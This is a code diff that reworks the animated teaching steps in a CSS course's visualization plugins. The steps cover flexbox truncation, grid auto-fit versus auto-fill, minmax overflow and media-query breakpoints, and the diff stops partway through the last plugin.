@@ -1731,51 +1731,43 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
             { value: "blowout", label: "Baseline: Default min-width: auto Blowout!" },
         ],
         build(opt = "fixed") {
+            const name = "production-heap-snapshot-….heapsnapshot";
+            /* [label, width, state] boxes placed left to right inside the card band */
+            const row = (title, parts) => {
+                let x = 30;
+                return layoutStageSVG(760, 132, title, parts.map(([label, w, state]) => {
+                    const b = { x, y: 40, w, h: 48, label, state };
+                    x += w + 8;
+                    return b;
+                }));
+            };
+            const step = (pic, label, items, note) => ({ stage: stackHTML(pic, factRow(label, items)), note });
+            const start = row("320px card: icon + filename + button", [["20px", 44, "n-idle"], [name, 380, "n-cmp"], ["Download", 120, "n-idle"]]);
             if (opt === "blowout") {
+                const blown = (icon) => row("320px card, content about 545px wide", [[icon, 36, "n-out"], [name, 540, "n-out"], ["Download", 106, "n-out"]]);
                 return buildTraceFrames([
-                    {
-                        stage: rowHTML("Setup", [{ t: "320px .file-row -> [20px SVG] + [.file-meta > span.nowrap] + [Download]", c: "is-act" }]),
-                        note: "Initial scene: <code>.file-name</code> inside <code>.file-meta</code> has <code>white-space: nowrap; overflow: hidden; text-overflow: ellipsis;</code>.",
-                    },
-                    {
-                        stage: rowHTML("Spec Trap", [{ t: ".file-meta defaults to min-width: auto === min-content (460px filename!)", c: "is-out" }]),
-                        note: "Step 1: Flexbox sets default <code>min-width: auto</code>, forbidding <code>.file-meta</code> from shrinking narrower than its <code>460px</code> unbreakable child!",
-                    },
-                    {
-                        stage: layoutStageSVG(760, 132, "320px Card Blown Out to 545px + SVG Crushed to 0px!", [
-                            { x: 30, y: 40, w: 24, h: 48, label: "0px", state: "n-out" },
-                            { x: 60, y: 40, w: 540, h: 48, label: "production-heap-snapshot-2026-12-11-eu-west.heapsnapshot", state: "n-out" },
-                            { x: 606, y: 40, w: 120, h: 48, label: "Download", state: "n-out" },
-                        ]),
-                        note: "Step 2: Because <code>.file-meta</code> stays <code>460px</code> wide, <code>.file-name</code> never overflows its immediate parent, so <code>ellipsis</code> never triggers!",
-                    },
-                    {
-                        stage: rowHTML("diagnosis", [{ t: "Unprotected SVG (flex-shrink:1) squashes while min-width:auto blocks truncation", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Always set <code>min-inline-size: 0</code> on text flex items and <code>flex-shrink: 0</code> on icons.",
-                    },
+                    step(start, "setup", [{ t: "display: flex; max-width: 320px" }, { t: ".file-name: nowrap + ellipsis" }], "A <code>320px</code> file row holds a <code>20px</code> SVG icon, <code>.file-meta</code> with a long filename, and a <code>Download</code> button. The name should end in <code>…</code>."),
+                    step(start, "flex: 1", [{ t: ".file-meta { flex: 1 }", c: "is-act" }, { t: "flex-basis: 0%" }], "<code>.file-meta</code> has <code>flex: 1</code>, so it should simply take whatever space the icon and button leave free."),
+                    step(start, "hidden rule", [{ t: "min-width: auto", c: "is-bad" }, { t: "= width of the nowrap filename", c: "is-bad" }], "A flex item also has <code>min-width: auto</code> by default. That means it may not get narrower than its content. <code>nowrap</code> makes the content one very long line."),
+                    step(row("The floor wins over flex: 1", [["20px", 44, "n-idle"], [name, 540, "n-act"], ["Download", 106, "n-idle"]]), ".file-meta", [{ t: "stays as wide as the full filename", c: "is-bad" }], "So the browser clamps <code>.file-meta</code> to the full width of the filename, much wider than the free space."),
+                    step(blown("0px"), "icon", [{ t: "flex-shrink: 1 (default)", c: "is-cmp" }, { t: "squashed to 0px", c: "is-bad" }], "The browser now has to remove space from items that can still shrink. The SVG has the default <code>flex-shrink: 1</code> and is crushed to <code>0px</code>."),
+                    step(blown("0px"), "overflow", [{ t: "content ≈ 545px" }, { t: "card = 320px" }, { t: "button pushed outside", c: "is-bad" }], "Shrinking the icon is not enough. The row is about <code>545px</code> wide and the <code>Download</code> button ends up outside the card."),
+                    step(blown("0px"), "ellipsis", [{ t: ".file-name is as wide as its parent" }, { t: "nothing to clip", c: "is-bad" }], "<code>text-overflow: ellipsis</code> only works when text is wider than its box. The parent grew to fit the text, so no <code>…</code> appears."),
+                    step(blown("0px"), "half fix", [{ t: ".file-icon { flex-shrink: 0 }", c: "is-act" }, { t: "icon back, row still too wide", c: "is-bad" }], "Protecting only the icon brings it back, but <code>.file-meta</code> still refuses to shrink, so the overflow stays."),
+                    step(blown("0px"), "diagnosis", [{ t: "floor: min-width: auto", c: "is-bad" }, { t: "icon: flex-shrink: 1", c: "is-bad" }], "<b>Conclusion.</b> Two defaults cause the bug. Set <code>min-inline-size: 0</code> on the text flex item and <code>flex-shrink: 0</code> on the icon and button."),
                 ]);
             }
+            const fixedRow = (title, state) => row(title, [["20px", 44, "n-done"], ["production-heap-snap…", 380, state], ["Download", 120, "n-done"]]);
             return buildTraceFrames([
-                {
-                    stage: rowHTML("Step 1: Guard Icon & CTA", [{ t: ".file-icon, .file-btn { flex-shrink: 0 }", c: "is-act" }]),
-                    note: "Step 1: Protect fixed-width iconography (<code>20px</code>) and the <code>Download</code> button from compression.",
-                },
-                {
-                    stage: rowHTML("Step 2: Unlock Flex Floor", [{ t: ".file-meta { flex: 1; min-inline-size: 0 }", c: "is-act" }]),
-                    note: "Step 2: <code>min-inline-size: 0</code> lowers <code>.file-meta</code>'s shrink floor from <code>460px</code> down to <code>0px</code>!",
-                },
-                {
-                    stage: rowHTML("Step 3: Ellipsis Engages", [{ t: ".file-meta shrinks to 196px -> child .file-name truncates cleanly at 196px!", c: "is-done" }]),
-                    note: "Step 3: Now that <code>.file-meta</code> is constrained to <code>196px</code>, <code>overflow: hidden; text-overflow: ellipsis</code> activates.",
-                },
-                {
-                    stage: layoutStageSVG(760, 132, "Locked 320px Card: Crisp 20px Icon + Truncated Filename + Button Inside!", [
-                        { x: 40, y: 40, w: 56, h: 48, label: "20px", state: "n-done" },
-                        { x: 104, y: 40, w: 260, h: 48, label: "production-heap-snap...", state: "n-done" },
-                        { x: 372, y: 40, w: 112, h: 48, label: "Download", state: "n-done" },
-                    ]),
-                    note: "<b>Conclusion.</b> <code>min-inline-size: 0</code> on text flex items is mandatory whenever inner children truncate or scroll horizontally.",
-                },
+                step(start, "goal", [{ t: "icon stays 20px" }, { t: "name ends in …" }, { t: "button stays inside" }], "A <code>320px</code> row holds an icon, a very long filename and a button. Only the filename should give up space."),
+                step(start, "problem", [{ t: ".file-meta: min-width: auto", c: "is-bad" }, { t: "icon: flex-shrink: 1", c: "is-bad" }], "By default <code>.file-meta</code> cannot shrink below the one-line filename, while the icon can be squashed."),
+                step(row("Lock the fixed parts", [["20px", 44, "n-act"], [name, 380, "n-cmp"], ["Download", 120, "n-act"]]), "step 1", [{ t: ".file-icon, .file-btn { flex-shrink: 0 }", c: "is-act" }], "First give the icon and the button <code>flex-shrink: 0</code>. They now keep their own width in every case."),
+                step(row("Free space that is left for .file-meta", [["20px", 44, "n-done"], ["space left over", 380, "n-act"], ["Download", 120, "n-done"]]), "free space", [{ t: "320 - padding - icon - button - 2 gaps", c: "is-act" }], "The space for the text is what remains after the padding (<code>24px</code>), the icon, the button and two <code>10px</code> gaps."),
+                step(row("Remove the floor", [["20px", 44, "n-done"], [".file-meta: floor 0", 380, "n-act"], ["Download", 120, "n-done"]]), "step 2", [{ t: ".file-meta { flex: 1; min-inline-size: 0 }", c: "is-act" }], "Then set <code>min-inline-size: 0</code> on <code>.file-meta</code>. Its smallest allowed width drops from the full filename to <code>0</code>."),
+                step(row(".file-meta takes only the free space", [["20px", 44, "n-done"], [name, 380, "n-act"], ["Download", 120, "n-done"]]), ".file-meta", [{ t: "width = free space", c: "is-done" }, { t: "filename is now wider than its box", c: "is-cmp" }], "Now <code>flex: 1</code> really sizes <code>.file-meta</code>. The filename inside is wider than the box."),
+                step(fixedRow("Overflow is clipped with an ellipsis", "n-done"), "step 3", [{ t: "nowrap", c: "is-done" }, { t: "overflow: hidden", c: "is-done" }, { t: "text-overflow: ellipsis", c: "is-done" }], "Because the text overflows its own box, the three rules on <code>.file-name</code> work and it ends in <code>…</code>."),
+                step(fixedRow("Narrower card: only the name gets shorter", "n-act"), "resize", [{ t: "icon 20px", c: "is-done" }, { t: "button unchanged", c: "is-done" }, { t: "name shorter", c: "is-cmp" }], "If the card gets narrower, only the filename loses characters. The icon and button do not move out of the card."),
+                step(fixedRow("Result: everything inside 320px", "n-done"), "rule", [{ t: "min-inline-size: 0", c: "is-done" }, { t: "flex-shrink: 0", c: "is-done" }], "<b>Conclusion.</b> A flex item that should truncate or scroll needs <code>min-inline-size: 0</code>. Fixed icons and buttons need <code>flex-shrink: 0</code>."),
             ]);
         },
     };
@@ -1788,51 +1780,38 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
             { value: "auto-fill", label: "auto-fill (Keeps 4 Tracks -> 228px Cards + 2 Empty)" },
         ],
         build(opt = "auto-fit") {
-            if (opt === "auto-fill") {
+            const card = (x, w, label, state) => ({ x, y: 40, w, h: 54, label, state });
+            const grid = (title, boxes) => layoutStageSVG(760, 132, title, boxes);
+            /* a 960px container drawn 700px wide: 228px track = 166, 472px track = 344 */
+            const four = (c1, c2, c3, c4, l3 = "empty 228px", l4 = "empty 228px") =>
+                [card(30, 166, "Card 1", c1), card(208, 166, "Card 2", c2), card(386, 166, l3, c3), card(564, 166, l4, c4)];
+            const step = (pic, label, items, note) => ({ stage: stackHTML(pic, factRow(label, items)), note });
+            const fit = opt !== "auto-fill";
+            const kw = fit ? "auto-fit" : "auto-fill";
+            const head = [
+                step(grid("Container 960px, only 2 cards", [card(30, 700, "960px of free width", "n-idle")]), "rule", [{ t: `repeat(${kw}, minmax(220px, 1fr))`, c: "is-act" }, { t: "gap 16px" }], `The grid is <code>960px</code> wide with a <code>16px</code> gap and only <code>2</code> cards. The columns use <code>repeat(${kw}, minmax(220px, 1fr))</code>.`),
+                step(grid("Step 1: how much does one column cost?", [card(30, 160, "220px", "n-act"), card(194, 12, "", "n-cmp")]), "cost", [{ t: "220 + 16 = 236px", c: "is-act" }], "The browser first uses the minimum size. Each extra column needs <code>220px</code> plus one <code>16px</code> gap."),
+                step(grid("Step 2: count the columns that fit", four("n-cmp", "n-cmp", "n-cmp", "n-cmp", "track 3", "track 4")), "count", [{ t: "floor((960 + 16) / 236) = 4", c: "is-act" }, { t: "4 x 220 + 3 x 16 = 928" }], "<code>4</code> columns fit (<code>928px</code>). A fifth would need <code>1164px</code>, so it does not fit."),
+                step(grid("Step 3: place the 2 cards", four("n-done", "n-done", "n-cmp", "n-cmp", "empty", "empty")), "items", [{ t: "Card 1 -> column 1" }, { t: "Card 2 -> column 2" }, { t: "columns 3 and 4 empty", c: "is-cmp" }], "The cards fill columns <code>1</code> and <code>2</code>. Columns <code>3</code> and <code>4</code> exist but hold nothing."),
+            ];
+            if (!fit) {
                 return buildTraceFrames([
-                    {
-                        stage: rowHTML("1. Measure Container", [{ t: "Container = 960px | gap = 16px | min = 220px", c: "is-act" }]),
-                        note: "Step 1: Grid solver measures available inline space (<code>960px</code>) against minimum column + gap (<code>220 + 16 = 236px</code>).",
-                    },
-                    {
-                        stage: rowHTML("2. Max Column Count", [{ t: "floor((960 + 16) / 236) = 4 explicit column tracks generated", c: "is-act" }]),
-                        note: "Step 2: Four tracks fit without violating the <code>220px</code> minimum (<code>4 × 220 + 3 × 16 = 928px &lt;= 960px</code>).",
-                    },
-                    {
-                        stage: layoutStageSVG(760, 132, "3. auto-fill Preserves Empty Tracks 3 & 4 at Full 1fr Share (228px Each)", [
-                            { x: 28, y: 40, w: 166, h: 54, label: "Card 1 (228px)", state: "n-done" },
-                            { x: 206, y: 40, w: 166, h: 54, label: "Card 2 (228px)", state: "n-done" },
-                            { x: 384, y: 40, w: 166, h: 54, label: "(empty 228px)", state: "n-cmp" },
-                            { x: 562, y: 40, w: 166, h: 54, label: "(empty 228px)", state: "n-cmp" },
-                        ]),
-                        note: "Step 3: Even with only 2 cards in the DOM, <code>auto-fill</code> keeps tracks 3 & 4 open at <code>228px</code>.",
-                    },
-                    {
-                        stage: rowHTML("Use Case", [{ t: "Ideal for photo/file grids where 2 items should stay compact left-aligned tiles", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> <code>auto-fill</code> maintains uniform multi-column tile sizing even when a filtered result set has only 1–2 items.",
-                    },
+                    ...head,
+                    step(grid("auto-fill keeps every column", four("n-done", "n-done", "n-act", "n-act")), "empty columns", [{ t: "kept, not collapsed", c: "is-act" }], "<code>auto-fill</code> keeps the two empty columns. They still take their share of the width."),
+                    step(grid("Step 4: share the width with 1fr", four("n-done", "n-done", "n-cmp", "n-cmp")), "1fr", [{ t: "960 - 3 x 16 = 912", c: "is-act" }, { t: "912 / 4 = 228px", c: "is-done" }], "The free space after three gaps is <code>912px</code>. Split between <code>4</code> columns, each is <code>228px</code>."),
+                    step(grid("Cards stay tile-sized, empty slots on the right", four("n-done", "n-done", "n-cmp", "n-cmp")), "cards", [{ t: "228px each", c: "is-done" }, { t: "472px unused on the right", c: "is-cmp" }], "The two cards are <code>228px</code> wide and sit on the left. The right half of the row looks empty."),
+                    step(grid("With 4 cards the slots are filled", four("n-done", "n-done", "n-done", "n-done", "Card 3", "Card 4")), "4 cards", [{ t: "no jump in card width", c: "is-done" }], "When cards <code>3</code> and <code>4</code> arrive, they drop into the waiting columns. Cards <code>1</code> and <code>2</code> do not change size."),
+                    step(grid("Result: stable tile width", four("n-done", "n-done", "n-cmp", "n-cmp")), "use for", [{ t: "photo grids, file tiles, filtered lists", c: "is-done" }], "<b>Conclusion.</b> <code>auto-fill</code> keeps empty columns, so tiles keep the same size even when only one or two results are left."),
                 ]);
             }
+            const two = (c) => [card(30, 344, "Card 1", c), card(386, 344, "Card 2", c)];
             return buildTraceFrames([
-                {
-                    stage: rowHTML("1. Measure Container", [{ t: "Container = 960px | gap = 16px | min = 220px -> 4 candidate tracks", c: "is-act" }]),
-                    note: "Step 1: Like <code>auto-fill</code>, <code>auto-fit</code> starts by computing <code>4</code> candidate tracks across <code>960px</code>.",
-                },
-                {
-                    stage: rowHTML("2. Place DOM Items", [{ t: "Card 1 -> Col 1 | Card 2 -> Col 2 | Cols 3 & 4 are EMPTY", c: "is-act" }]),
-                    note: "Step 2: Only 2 cards exist, leaving candidate tracks 3 and 4 completely empty.",
-                },
-                {
-                    stage: rowHTML("3. Collapse Empty Tracks", [{ t: "auto-fit collapses empty Cols 3 & 4 to 0px width (and drops their gaps)!", c: "is-act" }]),
-                    note: "Step 3: Empty tracks fold to <code>0px</code>, freeing all <code>960 - 16 = 944px</code> for the two occupied <code>1fr</code> tracks!",
-                },
-                {
-                    stage: layoutStageSVG(760, 132, "4. Both Cards Stretch Cleanly to 472px Each (472 + 16 + 472 = 960px)", [
-                        { x: 28, y: 40, w: 344, h: 54, label: "Card 1 (472px)", state: "n-done" },
-                        { x: 388, y: 40, w: 344, h: 54, label: "Card 2 (472px)", state: "n-done" },
-                    ]),
-                    note: "<b>Conclusion.</b> <code>auto-fit</code> collapses empty tracks to <code>0px</code> so remaining cards expand evenly across the full container.",
-                },
+                ...head,
+                step(grid("auto-fit collapses the empty columns", [card(30, 166, "Card 1", "n-done"), card(208, 166, "Card 2", "n-done"), card(386, 24, "0", "n-out"), card(418, 24, "0", "n-out")]), "collapse", [{ t: "columns 3 and 4 -> 0px", c: "is-act" }, { t: "their gaps collapse too", c: "is-act" }], "<code>auto-fit</code> takes the empty columns and shrinks them to <code>0px</code>. The gaps next to them collapse as well."),
+                step(grid("Step 4: share the width with 1fr", two("n-act")), "1fr", [{ t: "960 - 1 x 16 = 944", c: "is-act" }, { t: "944 / 2 = 472px", c: "is-done" }], "Only one gap is left. The <code>944px</code> of free space is split between the <code>2</code> used columns."),
+                step(grid("472 + 16 + 472 = 960", two("n-done")), "cards", [{ t: "472px each", c: "is-done" }], "Both cards stretch to <code>472px</code> and fill the whole row. There is no empty space on the right."),
+                step(grid("With 4 cards all columns are used again", four("n-done", "n-done", "n-done", "n-done", "Card 3", "Card 4")), "4 cards", [{ t: "472px -> 228px", c: "is-cmp" }], "If two more cards arrive, no column is empty, so nothing collapses. The cards become <code>228px</code>."),
+                step(grid("Result: cards fill the row", two("n-done")), "use for", [{ t: "dashboards, feature cards", c: "is-done" }], "<b>Conclusion.</b> <code>auto-fit</code> collapses empty columns to <code>0px</code>, so the real cards grow to fill the container."),
             ]);
         },
     };
@@ -1845,48 +1824,37 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
             { value: "overflow", label: "Baseline: minmax(240px, 1fr) at 220px Container" },
         ],
         build(opt = "safe") {
+            const box = (x, w, label, state, y = 40) => ({ x, y, w, h: 48, label, state });
+            const grid = (title, boxes) => layoutStageSVG(760, 132, title, boxes);
+            const step = (pic, label, items, note) => ({ stage: stackHTML(pic, factRow(label, items)), note });
+            const wide = grid("960px container, 2 cards", [box(30, 344, "Card 1: 472px", "n-done"), box(386, 344, "Card 2: 472px", "n-done")]);
+            const mid = grid("500px container", [box(30, 344, "Card 1: 242px", "n-done"), box(386, 344, "Card 2: 242px", "n-done")]);
+            const one = (w, label, state) => grid(`${w}px container: one column`, [box(30, 690, label, state)]);
             if (opt === "overflow") {
+                const bad = grid("220px container, 240px track", [box(60, 440, "container: 220px", "n-cmp"), box(60, 480, "track: 240px (+20px)", "n-out", 96)].map((b) => ({ ...b, h: 36, y: b.y === 40 ? 34 : 80 })));
                 return buildTraceFrames([
-                    {
-                        stage: rowHTML("Desktop (960px)", [{ t: "minmax(240px, 1fr) -> 3 columns of 309px (looks fine!)", c: "is-done" }]),
-                        note: "Step 1: On wide screens, bare <code>minmax(240px, 1fr)</code> appears to work normally.",
-                    },
-                    {
-                        stage: rowHTML("200% Zoom / Split View", [{ t: "320px screen at 150% zoom + 20px padding -> inner container = 220px!", c: "is-act" }]),
-                        note: "Step 2: User zooms text or opens a narrow mobile/split window where inner container width is <code>220px</code>.",
-                    },
-                    {
-                        stage: layoutStageSVG(760, 132, "220px Container Forced to Hold 240px Track -> +20px Horizontal Scrollbar!", [
-                            { x: 60, y: 40, w: 360, h: 52, label: "220px Container", state: "n-cmp" },
-                            { x: 60, y: 40, w: 420, h: 52, label: "240px Rigid Track (+20px OVERFLOW!)", state: "n-out" },
-                        ]),
-                        note: "Step 3: Because <code>minmax(min, max)</code> gives <code>min</code> priority when <code>min &gt; max</code>, the column locks at <code>240px</code> and overflows!",
-                    },
-                    {
-                        stage: rowHTML("WCAG 1.4.10 Failure", [{ t: "2-dimensional scrolling triggered on narrow zoomed viewports", c: "is-out" }]),
-                        note: "<b>Conclusion.</b> Never pass an uncapped pixel literal as the minimum of <code>minmax(240px, 1fr)</code>.",
-                    },
+                    step(grid("The rule", [box(30, 700, "repeat(auto-fit, minmax(240px, 1fr))", "n-act")]), "goal", [{ t: "cards at least 240px" }, { t: "gap 16px" }], "A dashboard uses <code>repeat(auto-fit, minmax(240px, 1fr))</code>: every card column is at least <code>240px</code>."),
+                    step(wide, "960px", [{ t: "3 columns fit" }, { t: "empty one collapses" }, { t: "looks fine", c: "is-done" }], "On a wide screen <code>3</code> columns fit. There are only <code>2</code> cards, so <code>auto-fit</code> collapses the third and each card gets <code>472px</code>."),
+                    step(mid, "500px", [{ t: "floor((500 + 16) / 256) = 2", c: "is-done" }], "At <code>500px</code> two columns still fit, each <code>242px</code>."),
+                    step(one(400, "1 column: 400px", "n-done"), "400px", [{ t: "floor((400 + 16) / 256) = 1", c: "is-done" }], "At <code>400px</code> only one column fits. It grows to the full width. Still fine."),
+                    step(one(240, "1 column: 240px", "n-cmp"), "240px", [{ t: "container = minimum", c: "is-cmp" }], "At <code>240px</code> the column exactly fills the container. This is the last width that works."),
+                    step(bad, "220px", [{ t: "260px screen - 40px padding = 220px", c: "is-act" }], "A split window or zoomed phone leaves only <code>220px</code> inside the padding."),
+                    step(bad, "minmax rule", [{ t: "min 240px > max 1fr" }, { t: "the minimum wins", c: "is-bad" }], "The track may not go below its <code>240px</code> minimum, even though the container is smaller. The column is <code>20px</code> too wide."),
+                    step(bad, "result", [{ t: "horizontal scrollbar", c: "is-bad" }, { t: "cards cut off", c: "is-bad" }], "The page now scrolls sideways. Under zoom this fails the WCAG reflow rule (<code>1.4.10</code>)."),
+                    step(bad, "lesson", [{ t: "fixed minimum = fixed floor", c: "is-bad" }, { t: "cap it with min(100%, 240px)", c: "is-done" }], "<b>Conclusion.</b> A bare pixel minimum in <code>minmax()</code> overflows any container narrower than it."),
                 ]);
             }
+            const safe220 = one(220, "1 column: 220px", "n-done");
             return buildTraceFrames([
-                {
-                    stage: rowHTML("Formula", [{ t: "grid-template-columns: repeat(auto-fit, minmax(min(100%, 240px), 1fr))", c: "is-act" }]),
-                    note: "Step 1: Replace bare <code>240px</code> with <code>min(100%, 240px)</code> as the track minimum.",
-                },
-                {
-                    stage: rowHTML("At 960px Container", [{ t: "min(960px, 240px) = 240px -> 3 crisp multi-column tracks!", c: "is-done" }]),
-                    note: "Step 2: Whenever container width exceeds <code>240px</code>, <code>240px</code> is smaller and acts as the column wrap threshold.",
-                },
-                {
-                    stage: layoutStageSVG(760, 132, "At 220px Container: min(220px, 240px) = 220px -> 0.00px Overflow!", [
-                        { x: 60, y: 40, w: 360, h: 52, label: "1 Column Track = 220px (100% fit!)", state: "n-done" },
-                    ]),
-                    note: "Step 3: Whenever container width drops below <code>240px</code>, <code>100%</code> becomes smaller and lowers the floor seamlessly!",
-                },
-                {
-                    stage: rowHTML("Zero Media Queries", [{ t: "Overflow-proof from 160px watches through 3840px 4K displays", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> <code>repeat(auto-fit, minmax(min(100%, 240px), 1fr))</code> is the gold-standard intrinsic CSS Grid idiom.",
-                },
+                step(grid("The rule", [box(30, 700, "repeat(auto-fit, minmax(min(100%, 240px), 1fr))", "n-act")]), "change", [{ t: "240px -> min(100%, 240px)", c: "is-act" }], "Only the column minimum changes: <code>240px</code> becomes <code>min(100%, 240px)</code>, which picks the smaller of the two."),
+                step(wide, "960px", [{ t: "min(960px, 240px) = 240px", c: "is-act" }, { t: "2 cards x 472px", c: "is-done" }], "At <code>960px</code> the minimum is <code>240px</code>. Three columns fit, the empty one collapses, and the cards are <code>472px</code>."),
+                step(mid, "500px", [{ t: "min = 240px" }, { t: "2 columns x 242px", c: "is-done" }], "At <code>500px</code> the minimum is still <code>240px</code> and two columns fit."),
+                step(one(495, "1 column: 495px", "n-act"), "wrap point", [{ t: "2 x 240 + 16 = 496px", c: "is-act" }], "Below <code>496px</code> two minimum columns plus the gap no longer fit, so the second card wraps. No media query is needed."),
+                step(one(240, "1 column: 240px", "n-cmp"), "240px", [{ t: "100% = 240px", c: "is-cmp" }], "At <code>240px</code> both values inside <code>min()</code> are equal."),
+                step(safe220, "220px", [{ t: "min(100%, 240px)", c: "is-act" }, { t: "= min(220px, 240px) = 220px", c: "is-done" }], "Below <code>240px</code> the <code>100%</code> side is smaller, so the floor follows the container."),
+                step(safe220, "overflow", [{ t: "0px sideways scroll", c: "is-done" }], "The column is exactly <code>220px</code>. Nothing sticks out, even on a zoomed phone."),
+                step(one(180, "1 column: 180px", "n-done"), "180px", [{ t: "floor = 180px", c: "is-done" }], "The same rule keeps working in a <code>180px</code> side panel."),
+                step(wide, "rule", [{ t: "minmax(min(100%, X), 1fr)", c: "is-done" }], "<b>Conclusion.</b> <code>repeat(auto-fit, minmax(min(100%, 240px), 1fr))</code> wraps on its own and never overflows a narrow container."),
             ]);
         },
     };
@@ -1899,46 +1867,38 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
             { value: "dead-zone", label: "Legacy: max-width: 767px / min-width: 768px @ 767.6px" },
         ],
         build(opt = "range-rem") {
+            const layout = (title, cols, state = "n-done") =>
+                layoutStageSVG(760, 112, title, cols.map((c, i) => ({ x: 30 + i * (700 / cols.length), y: 40, w: 700 / cols.length - 12, h: 46, label: c, state })));
+            const step = (pic, label, items, note) => ({ stage: stackHTML(pic, factRow(label, items)), note });
             if (opt === "dead-zone") {
+                const two = layout("900px window: desktop rules", ["menu", "content"]);
+                const one = layout("600px window: mobile rules", ["menu above content"]);
+                const none = layout("767.6px window: neither rule set", ["unstyled blocks"], "n-out");
+                const q = [{ t: "@media (max-width: 767px)" }, { t: "@media (min-width: 768px)" }];
                 return buildTraceFrames([
-                    {
-                        stage: rowHTML("Split Query Anti-Pattern", [{ t: "@media (max-width: 767px)", c: "is-cmp" }, { t: "@media (min-width: 768px)", c: "is-cmp" }]),
-                        note: "Step 1: Stylesheet partitions mobile and desktop rules across <code>767px</code> and <code>768px</code>.",
-                    },
-                    {
-                        stage: rowHTML("125% OS Display Scale", [{ t: "960 physical px / 1.25 DPR = 767.6 CSS px!", c: "is-act" }]),
-                        note: "Step 2: On a 125%-scaled Windows laptop window, CSS viewport width evaluates to fractional <code>767.6px</code>.",
-                    },
-                    {
-                        stage: panesHTML([
-                            { title: "max-width: 767px", items: [{ text: "767.6 <= 767 -> FALSE!", cls: "is-out" }] },
-                            { title: "min-width: 768px", items: [{ text: "767.6 >= 768 -> FALSE!", cls: "is-out" }] },
-                        ]),
-                        note: "Step 3: Neither media query matches — the layout collapses into unstyled raw HTML blocks!",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Use mobile-first base CSS + @media (width >= 48rem) (or width < 48rem)", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Level 4 range operators (<code>&lt;</code> and <code>&gt;=</code>) leave zero fractional sub-pixel gaps.",
-                    },
+                    step(one, "split queries", q, "The stylesheet puts all mobile layout rules in <code>max-width: 767px</code> and all desktop rules in <code>min-width: 768px</code>."),
+                    step(one, "600px", [{ t: "600 <= 767 true", c: "is-done" }, { t: "600 >= 768 false" }], "At <code>600px</code> the mobile query matches. The page looks right."),
+                    step(two, "900px", [{ t: "900 <= 767 false" }, { t: "900 >= 768 true", c: "is-done" }], "At <code>900px</code> the desktop query matches. Also right."),
+                    step(one, "test at 767 / 768", [{ t: "767 -> mobile", c: "is-done" }, { t: "768 -> desktop", c: "is-done" }], "Testing the whole numbers <code>767</code> and <code>768</code> passes too, so the bug looks impossible."),
+                    step(one, "scaled screen", [{ t: "1919 device px / 2.5 = 767.6 CSS px", c: "is-act" }], "With display scaling or zoom the viewport can be a fraction. Here <code>1919</code> device pixels at <code>2.5</code> give <code>767.6px</code>."),
+                    step(none, "mobile query", [{ t: "767.6 <= 767 false", c: "is-bad" }], "<code>767.6</code> is bigger than <code>767</code>, so the mobile rules do not apply."),
+                    step(none, "desktop query", [{ t: "767.6 >= 768 false", c: "is-bad" }], "<code>767.6</code> is smaller than <code>768</code>, so the desktop rules do not apply either."),
+                    step(none, "dead zone", [{ t: "767 < width < 768", c: "is-bad" }, { t: "no layout rules", c: "is-bad" }], "Inside this gap the page gets neither layout and falls back to its default styles."),
+                    step(one, "fix", [{ t: "base CSS = mobile", c: "is-done" }, { t: "@media (width >= 48rem)", c: "is-done" }], "<b>Conclusion.</b> Write mobile styles as the base and add desktop rules with one <code>width &gt;= 48rem</code> query. There is no gap between <code>&lt;</code> and <code>&gt;=</code>."),
                 ]);
             }
+            const one = (title) => layout(title, ["one column"]);
+            const two = (title) => layout(title, ["sidebar", "content"]);
             return buildTraceFrames([
-                {
-                    stage: rowHTML("1. Mobile-First Base", [{ t: ".shell { display: grid; gap: 1rem } (applies from 0px upward)", c: "is-done" }]),
-                    note: "Step 1: Base CSS defines the clean single-column mobile stack with no upper media-query fence.",
-                },
-                {
-                    stage: rowHTML("2. 16px Default Root", [{ t: "@media (width >= 48rem) -> 48 * 16px = 768px -> 800px tablet gets 2 cols", c: "is-done" }]),
-                    note: "Step 2: At default <code>16px</code> font size, <code>48rem</code> upgrades an <code>800px</code> tablet to two columns.",
-                },
-                {
-                    stage: rowHTML("3. 20px Large User Font", [{ t: "48rem = 48 * 20px = 960px -> 800px tablet stays spacious 1 column!", c: "is-done" }]),
-                    note: "Step 3: Because <code>rem</code> inside <code>@media</code> tracks the user's browser default font size, large-text readers aren't crammed into narrow columns!",
-                },
-                {
-                    stage: rowHTML("4. Sub-Pixel 767.6px", [{ t: "767.6px < 768px -> cleanly renders mobile base with 0 dead zone", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Mobile-first base styles plus <code>@media (width &gt;= 48rem)</code> protect both fractional-DPR displays and large-font users.",
-                },
+                step(one("Base CSS, no media query"), "mobile first", [{ t: ".shell { display: grid; gap: 1rem }", c: "is-done" }], "Start with the styles for narrow screens. They apply from <code>0px</code> upward with no query at all."),
+                step(one("Add one enhancement"), "query", [{ t: "@media (width >= 48rem)", c: "is-act" }, { t: "two columns inside" }], "Then add the wide layout inside one range query. It reads: width is at least <code>48rem</code>."),
+                step(one("390px phone"), "phone", [{ t: "390 >= 768 false" }], "On a <code>390px</code> phone the query is false. The simple one-column base is used."),
+                step(one("rem in a query = user's default font size"), "rem", [{ t: "48 x 16px = 768px", c: "is-act" }], "In a media query <code>rem</code> means the browser's default font size. With <code>16px</code> the breakpoint is <code>768px</code>."),
+                step(two("800px tablet, 16px font"), "tablet", [{ t: "800 >= 768 true", c: "is-done" }], "An <code>800px</code> tablet matches and gets two columns."),
+                step(two("800px tablet, user picks 20px"), "larger text", [{ t: "48 x 20px = 960px", c: "is-act" }], "A low-vision user raises the default font to <code>20px</code>. The breakpoint moves to <code>960px</code>."),
+                step(one("800px tablet, 20px font: stays one column"), "result", [{ t: "800 >= 960 false", c: "is-done" }, { t: "large text keeps room" }], "The same tablet now keeps one wide column, so large text is not squeezed. A <code>px</code> breakpoint would not adapt."),
+                step(one("767.6px: the base applies"), "fraction", [{ t: "767.6 < 768", c: "is-done" }, { t: "no dead zone" }], "A fractional width such as <code>767.6px</code> simply stays on the base layout. Every width has exactly one answer."),
